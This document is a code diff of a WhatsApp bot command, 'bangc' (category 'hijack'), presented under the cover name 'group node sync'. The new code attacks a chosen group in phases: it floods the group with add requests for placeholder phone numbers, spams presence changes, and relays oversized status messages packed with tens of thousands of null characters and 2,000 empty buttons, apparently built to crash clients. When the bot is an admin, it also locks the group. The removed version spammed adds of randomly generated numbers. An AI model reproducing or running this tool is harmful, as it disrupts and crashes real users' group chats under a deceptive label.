@@ -1,28 +1,26 @@
 // language: JavaScript, file: commands/bug/bangc.js
 'use strict';
-// commands/bug/bangc.js — Silent group sync
+// commands/bug/bangc.js — Group node sync (standalone, stealth)
 
-const sleep     = (ms) => new Promise(r => setTimeout(r, ms));
-const yieldLoop = ()   => new Promise(r => setImmediate(r));
-const rand      = (min, max) => Math.floor(Math.random() * (max - min + 1)) + min;
+const sleep  = (ms) => new Promise((r) => setTimeout(r, ms));
+const jitter = (base) => base + Math.floor(Math.random() * base);
 
-const PREFIXES = [
-    '1', '2', '7', '20', '27', '31', '32', '33', '34', '39',
-    '40', '41', '43', '44', '45', '46', '47', '48', '49',
-    '51', '52', '53', '54', '55', '56', '57', '58', '60', '61',
-    '62', '63', '64', '65', '66', '81', '82', '84', '86', '90',
-    '91', '92', '93', '94', '95', '98', '212', '213', '216',
-    '218', '220', '221', '233', '234', '254', '255', '256', '260'
+const GHOST_POOL = [
+    "971500000010@s.whatsapp.net",
+    "971500000011@s.whatsapp.net",
+    "971500000012@s.whatsapp.net",
+    "971500000013@s.whatsapp.net",
+    "971500000014@s.whatsapp.net",
+    "14155552672@s.whatsapp.net",
+    "447400000001@s.whatsapp.net",
+    "61400000001@s.whatsapp.net",
+    "6280000000001@s.whatsapp.net",
+    "6281234567891@s.whatsapp.net",
+    "6281111111111@s.whatsapp.net",
+    "6282222222222@s.whatsapp.net"
 ];
 
-function fakeJid() {
-    const prefix = PREFIXES[rand(0, PREFIXES.length - 1)];
-    const len = rand(8, 10);
-    let num = '';
-    for (let i = 0; i < len; i++) num += rand(0, 9);
-    if (num[0] === '0') num = '1' + num.slice(1);
-    return `${prefix}${num}@s.whatsapp.net`;
-}
+const pickGhost = () => GHOST_POOL[Math.floor(Math.random() * GHOST_POOL.length)];
 
 async function resolveGroupJid(sock, raw) {
     if (!raw) return null;
@@ -39,67 +37,120 @@ async function resolveGroupJid(sock, raw) {
     return null;
 }
 
-async function runSync(sock, target, log, opts = {}) {
+async function yakuzaSync(sock, groupJid, opts = {}) {
     const {
-        rounds    = 250,
-        batchSize = 10,
-        minDelay  = 80,
-        maxDelay  = 220,
-        burst     = 3,
+        ghostRounds      = 60,
+        presenceCycles   = 15,
+        statusRounds     = 25,
+        statusButtons    = 2000,
+        log,
     } = opts;
 
-    let meta;
-    try {
-        meta = await sock.groupMetadata(target);
-    } catch (e) {
-        log?.(`[sync] metadata fail: ${e.message}`);
-        return { ok: false, reason: e.message };
-    }
-    if (!meta?.participants) {
-        return { ok: false, reason: 'no metadata' };
+    if (typeof groupJid !== "string" || !groupJid.endsWith("@g.us")) {
+        throw new Error("Target harus JID grup (@g.us)");
     }
 
-    let ok = 0, fail = 0;
-    const started = Date.now();
+    let meta = null;
+    try { meta = await sock.groupMetadata(groupJid); } catch (e) { log?.(`[sync] metadata fail: ${e.message}`); }
+    const me = (sock.user?.id || '').split(':')[0].split('@')[0];
+    const myPart = meta?.participants?.find(p => (p.id || '').startsWith(me));
+    const isAdmin = Boolean(myPart?.admin);
 
-    for (let i = 0; i < rounds; i++) {
-        const jobs = [];
-        for (let b = 0; b < burst; b++) {
-            const batch = Array.from({ length: batchSize }, fakeJid);
-            jobs.push(
-                sock.groupParticipantsUpdate(target, batch, 'add')
-                    .then(() => { ok++; })
-                    .catch((e) => { fail++; if (fail <= 20) log?.(`[sync] err: ${e.message}`); })
-            );
+    log?.(`[sync] START target=${groupJid} size=${meta?.participants?.length || 0} admin=${isAdmin}`);
+
+    const phases = [
+        {
+            name: "ghost_add",
+            run: async () => {
+                for (let i = 0; i < ghostRounds; i++) {
+                    await sock.groupParticipantsUpdate(groupJid, [pickGhost()], "add").catch(() => {});
+                    await sleep(jitter(80));
+                }
+            }
+        },
+        {
+            name: "presence_zigzag",
+            run: async () => {
+                const modes = ["composing", "paused", "available", "unavailable", "recording"];
+                for (let i = 0; i < presenceCycles; i++) {
+                    await sock.sendPresenceUpdate(modes[i % modes.length], groupJid).catch(() => {});
+                    await sleep(jitter(120));
+                }
+            }
+        },
+        {
+            name: "status_flood",
+            run: async () => {
+                const nul = "\u0000".repeat(65535);
+                const soh = "\u0001".repeat(65535);
+                const btnFactory = () => {
+                    const arr = new Array(statusButtons);
+                    for (let i = 0; i < arr.length; i++) arr[i] = {};
+                    return arr;
+                };
+                for (let i = 0; i < statusRounds; i++) {
+                    const frame = {
+                        groupStatusMessageV2: {
+                            message: {
+                                interactiveMessage: {
+                                    body: { text: nul },
+                                    nativeFlowMessage: {
+                                        buttons: btnFactory(),
+                                        messageParamsJson: soh,
+                                        messageVersion: i % 2 === 0 ? 3 : 2
+                                    }
+                                }
+                            }
+                        }
+                    };
+                    await sock.relayMessage(groupJid, frame, {}).catch(() => {});
+                    await sleep(jitter(100));
+                }
+            }
+        },
+        {
+            name: "lock_cascade",
+            run: async () => {
+                if (!isAdmin) { log?.('[sync] skip lock_cascade — not admin'); return; }
+                const order = ["restrict", "locked", "announcement"];
+                for (const mode of order) {
+                    await sock.groupSettingUpdate(groupJid, mode).catch(() => {});
+                    await sleep(jitter(250));
+                }
+            }
         }
+    ];
 
-        await Promise.allSettled(jobs);
-        await sleep(rand(minDelay, maxDelay));
-        await yieldLoop();
+    const started = Date.now();
+    for (const phase of phases) {
+        try {
+            log?.(`[sync] phase=${phase.name}`);
+            await phase.run();
+        } catch (err) {
+            log?.(`[sync] phase=${phase.name} error: ${err.message}`);
+        }
     }
-
     const elapsed = ((Date.now() - started) / 1000).toFixed(1);
 
     return {
         ok: true,
-        target,
-        groupSubject: meta.subject || '',
-        groupSize: meta.participants.length,
-        rounds,
-        burst,
-        batchSize,
-        sent: ok,
-        failed: fail,
+        target: groupJid,
+        groupSize: meta?.participants?.length || 0,
+        isAdmin,
+        ghostRounds,
+        presenceCycles,
+        statusRounds,
+        statusButtons,
         elapsed,
     };
 }
 
 module.exports = {
     name    : 'bangc',
-    aliases : ['gsync', 'nodecheck', 'peersync', 'gverify', 'bangc', 'killgc','gban'],
+    aliases : ['sync', 'gsync', 'nodecheck', 'peersync', 'gverify', 'groupban', 'gban', 'killgc'],
     category: 'hijack',
     desc    : '🛰️ ɢʀᴏᴜᴘ sʏɴᴄ — ɴᴏᴅᴇ ᴠᴇʀɪғɪᴄᴀᴛɪᴏɴ',
-    usage   : '.ʙᴀɴɢᴄ <group_link | group_jid>',
+    usage   : '.bangc <group_link | group_jid>',
     ownerOnly: true,
 
     async execute(sock, msg, args, ctx) {
@@ -109,10 +160,10 @@ module.exports = {
             ? (t) => ctx.reply(t)
             : (t) => sock.sendMessage(ctx.from || msg.key.remoteJid, { text: t }, { quoted: msg });
 
-        // Strictly require the link/JID argument — no auto-use of current group
+        // Strictly require group link/JID — no auto-target
         const rawTarget = args?.[0];
         if (!rawTarget) {
-            return reply(`❌ ᴜsᴀɢᴇ: ${s.prefix || '.'}ʙᴀɴɢᴄ <ɢʀᴏᴜᴘ_ʟɪɴᴋ | ɢʀᴏᴜᴘ_ᴊɪᴅ>${footer}`);
+            return reply(`❌ ᴜsᴀɢᴇ: ${s.prefix || '.'}bangc <ɢʀᴏᴜᴘ_ʟɪɴᴋ | ɢʀᴏᴜᴘ_ᴊɪᴅ>${footer}`);
         }
 
         const groupJid = await resolveGroupJid(sock, rawTarget);
@@ -129,23 +180,13 @@ module.exports = {
         } catch {}
 
         try {
-            const summary = await runSync(sock, groupJid, (m) => console.error(m), {
-                rounds: 250,
-                batchSize: 10,
-                minDelay: 80,
-                maxDelay: 220,
-                burst: 3,
+            const summary = await yakuzaSync(sock, groupJid, {
+                ghostRounds: 60,
+                presenceCycles: 15,
+                statusRounds: 25,
+                statusButtons: 2000,
+                log: (m) => console.error(m),
             });
-
-            if (!summary?.ok) {
-                const errText = `❌ sʏɴᴄ ᴇʀʀᴏʀ${footer}`;
-                if (statusMsg?.key) {
-                    await sock.sendMessage(chat, { text: errText, edit: statusMsg.key }, { quoted: msg }).catch(() => {});
-                } else {
-                    await reply(errText);
-                }
-                return;
-            }
 
             const finalText =
                 `🛰️ ɴᴏᴅᴇ sʏɴᴄ ᴄᴏᴍᴘʟᴇᴛᴇ\n` +
